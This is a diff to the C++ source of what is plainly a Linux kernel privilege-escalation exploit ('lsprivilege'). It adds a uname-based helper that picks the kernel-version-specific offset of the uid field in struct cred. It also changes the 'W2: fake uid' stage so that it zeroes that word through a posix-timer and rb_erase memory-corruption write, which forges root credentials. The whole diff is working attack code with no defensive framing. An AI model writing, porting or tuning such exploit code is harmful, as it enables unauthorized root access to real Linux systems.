@@ -31,6 +31,7 @@
 
 #include <cstdint>
 #include <cstdio>
+#include <sys/utsname.h>
 #include <string>
 #include <sys/stat.h>
 
@@ -122,6 +123,19 @@ namespace lsprivilege::session::backend {
             return StageResult::Failed;
         }
 
+        /* 6.1 keeps cred->usage 32-bit, so uid is at cred+4; 6.6 moved it to
+         * cred+8.  rb_erase leaves the target pointer in the gid word, and the
+         * follow-up zero write must clear the uid/gid word where it really is. */
+        uint64_t cred_uid_word_offset() {
+            struct utsname u {};
+            int major = 0, minor = 0;
+            if (uname(&u) == 0 && std::sscanf(u.release, "%d.%d", &major, &minor) == 2 &&
+                (major < 6 || (major == 6 && minor < 6))) {
+                return 4;
+            }
+            return 8;
+        }
+
         StageResult w2(ExploitSession &session, VictimChain &chain, uint64_t &task_out) {
             struct ptimer_config config{};
             if (!route::posix_timer_build_config(session.profile, session.addresses,
@@ -182,7 +196,7 @@ namespace lsprivilege::session::backend {
                         return !planted ||
                                write_stage(
                                        session,
-                                       static_cast<uintptr_t>(planted + 8),
+                                       static_cast<uintptr_t>(planted + cred_uid_word_offset()),
                                        static_cast<int32_t>(memory::WriteMode::Zero),
                                        "W2: fake uid");
                     },
